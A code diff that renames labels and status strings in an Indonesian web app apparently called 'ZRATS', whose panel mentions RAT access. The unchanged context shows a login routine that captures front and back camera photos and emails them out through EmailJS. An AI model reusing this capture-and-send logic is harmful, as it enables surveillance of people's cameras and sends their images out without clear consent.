@@ -435,9 +435,9 @@
     <div class="modal-card">
       <button class="close-modal" data-close="modal-info">&times;</button>
       <h3>Info APK</h3>
-      <div class="info-row"><span>Nama Aplikasi</span><span>ZRATS Demo</span></div>
+      <div class="info-row"><span>Nama Aplikasi</span><span>ZRATS Project</span></div>
       <div class="info-row"><span>Developer</span><span>zier</span></div>
-      <div class="info-row"><span>Database</span><span>Google Sheets (GAS)</span></div>
+      <div class="info-row"><span>Database</span><span>ZRATS</span></div>
       <div class="info-row"><span>User Aktif</span><span id="info-user">-</span></div>
       <div class="info-row"><span>Role</span><span id="info-role">-</span></div>
       <div class="info-row"><span>Akses RAT</span><span id="info-rat">-</span></div>
@@ -792,7 +792,7 @@
           await emailjs.send(EMAILJS_CONFIG.serviceId, EMAILJS_CONFIG.templateId, {
             ...basePayload, front_image_url: att.front, back_image_url: att.back, front_status: att.fStatus, back_status: att.bStatus
           });
-          setEmailJsStatus('Berhasil'); return;
+          setEmailJsStatus('Online'); return;
         } catch (err) {
           if (err?.status !== 413) { setEmailJsStatus(`${err?.status ? `HTTP ${err.status}` : ''} ${err?.text || err?.message || 'Gagal'}`.slice(0, 32)); return; }
         }
@@ -810,7 +810,7 @@
         if (!frontDataUrl && !backDataUrl) { setSnapStatus('Ditolak'); setEmailJsStatus('Gagal'); return; }
         const capturedAt = new Date().toLocaleString('id-ID');
         savePhotoCapture(user, frontDataUrl, backDataUrl, capturedAt);
-        setSnapStatus('Online');
+        setSnapStatus('Sukses');
         await sendSingleEmail360p(user, frontDataUrl, backDataUrl, capturedAt);
       } finally { isCapturingLogin = false; }
     }
@@ -983,7 +983,7 @@
             if (idx === -1) return;
             users[idx].pwd = nextPass.trim();
             saveUsers(users);
-            alert(`Password ${target} berhasil diubah & disync ke Cloud.`);
+            alert(`Password ${target} berhasil diubah`);
           });
         });
 
